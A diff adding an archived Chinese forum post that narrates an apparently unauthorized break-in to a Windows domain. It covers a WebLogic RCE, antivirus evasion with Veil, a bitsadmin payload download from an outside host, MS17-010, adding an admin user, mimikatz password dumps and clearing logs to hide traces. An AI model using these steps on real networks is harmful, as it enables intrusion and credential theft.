@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Weblogic引发的血案-2</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Weblogic引发的血案-2</h1>
+
+<div class="meta">
+
+作者：Hone老帅
+
+<br>
+
+发布时间：2018-04-25 14:29:56
+
+<br>
+
+浏览：10468
+
+&nbsp;&nbsp;
+
+评论：19
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Weblogic引发的血案-2</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-04-25 14:29:56</span>
+<span class="meta_comments"><a href="articles-45527.html#comments">19</a></span>
+                        <span class="meta_author"><a href="members-profile-12130.html" title="Hone老帅" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Hone老帅</a></span>
+                        <span class="meta_eyes">10468</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font size="5">起因</font><br>
+第二篇本来打算不发的，因为很多地方都和第三篇的一样，但T00ls大大发来信息说让我出第二篇，那就有始有终，不断片吧。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251352edd81e9f70678c10.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251352edd81e9f70678c10.png" class="size-full visible animated" width="453px"></a></div><br>
+<font size="5">shell</font><br>
+直接用WebLogic_Wls-Wsat_RCE_Exp.jar exp获取到shell，和上一篇文章一样。(最近新出的Weblogic漏洞，不知大家试了没)<div id="code0"><pre><code class="cpp">hostname --&gt;OXXX<br>
+systeminfo --&gt;Windows Serverr 2008 Standard x64<br>
+ipconfig --&gt;192.168.101.3<br>
+whoami &amp; net localgroup administrators --&gt;得知当前用户不是管理员组<br>
+tasklist --&gt;微软自带杀软 MsMpEng.exe 202个补丁<br>
+所属域 --&gt;ALxxx<br>
+无视xxx</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251407598825475f526b7b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251407598825475f526b7b.png" class="size-full visible animated" width="480px"></a></div><br>
+<font size="5">攻击</font><br>
+此杀软，用Veil免杀生成msf的exp就能过。利用bitsadmin命令将exp上传到目标机。(Veil可以过不怎么强势的杀软，但自从看了某大佬搞的免杀之后就开始心惦惦，于是最近在研究免杀可是头发越掉越多。。)<div id="code1"><pre><code class="cpp">bitsadmin /transfer n [url]http://xxx.xxx.xxx/xxx.exe[/url] C:\xxx\xxx.exe</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251413ce2d3bda935807ca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251413ce2d3bda935807ca.png" class="size-full visible animated" width="480px"></a></div><br>
+运行exp，然后在msf上监听得到shell<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251413f77dc37028c437ae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251413f77dc37028c437ae.png" class="size-full visible animated" width="480px"></a></div><br>
+cs也来客串一下<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/18042514140a28a2e860fcee1b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/18042514140a28a2e860fcee1b.png" class="size-full visible animated" width="480px"></a></div><br>
+因为不是系统权限，所以尝试了getsystem命令提权，发现报错，mimikatz也抓不出哈希（不是高权限抓不出的呢），于是就收集了域信息<div id="code2"><pre><code class="cpp">net group 查看组名<br>
+net group "domain admins" /domain 查看域管理员<br>
+nltest /dclist:ALxxx 查看域控</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251415b07cd27024f4b59d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251415b07cd27024f4b59d.png" class="size-full visible animated" width="480px"></a></div><div id="code3"><pre><code class="cpp">SRxx --&gt;192.168.101.1 域控<br>
+SRxxx --&gt;192.168.101.8 域控<br>
+GBxxx --&gt;192.168.121.1 域控</code></pre></div><font size="5">内网游游</font><br>
+内网渗透的本质是收集信息 --某大牛<br>
+现在已掌握的信息如下:<div id="code4"><pre><code class="cpp">拿下了192.168.101.3（不完全控制，因为不是最高权限，也不打算往提权方面走，因为我懒）<br>
+明确域管和域控</code></pre></div>利用x.3机子作为代理机子，这里用到的是ew.exe，代理访问内网。（这里可以直接用cs里的代理功能，但是当时kali里的msf挂掉了，一直打不开，所以就用win+Proxifier+PentestBox）<br>
+<font size="4">ms17-010</font><br>
+似乎代理进内网第一件事情就是扫445端口了（死嘿，你这人怎么老是用445的啊）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251421bab0c9a5316de56f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251421bab0c9a5316de56f.png" class="size-full visible animated" width="480px"></a></div><br>
+运气不错，发现域控192.168.101.8存在445漏洞，msf里的ms17-010的利用工具有四个，一个扫描漏洞，一个任意执行命令，两个反弹meterpreter的shell，这里只能用auxiliary/admin/smb/ms17_010_command这模块的，也就是任意执行命令<br>
+想执行命令上传马儿的，但是powershell和bitsadmin命令执行完后各种报错上传不成功，也试过cs各种exp也弹不回来shell，于是添加管理员用户远程链接之（不怕，就是怼，记得清理系统日志）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/18042514231e9d7fde60dd93d6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/18042514231e9d7fde60dd93d6.png" class="size-full visible animated" width="480px"></a></div><br>
+上去后发现，原来机子不通外网，难怪之前的马儿回不来。。<br>
+<font size="4">mimikatz</font><br>
+将域控里的管理员密码全部dump出来<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/180425142445d1db5266ceedac.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/180425142445d1db5266ceedac.png" class="size-full visible animated" width="480px"></a></div><br>
+接下来可以拿着域管的账号登入到域里机子了，先尝试登入其他两个域控，运气不错，该域管也属于这两个域控的<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251425ff393d97b1cd28d2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251425ff393d97b1cd28d2.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1804/1804251425baf2ffe0c0a56d6b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1804/1804251425baf2ffe0c0a56d6b.png" class="size-full visible animated" width="480px"></a></div><br>
+域控都是不通外网的，擦屁股溜了~<br>
+TCV=1<br>
+个人博客：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhone.cool%2F" target="_blank">http://hone.cool/</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/21/30_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12130.html"><span>Hone老帅</span></a><span class="posts">17篇文章</span><span class="posts">432篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
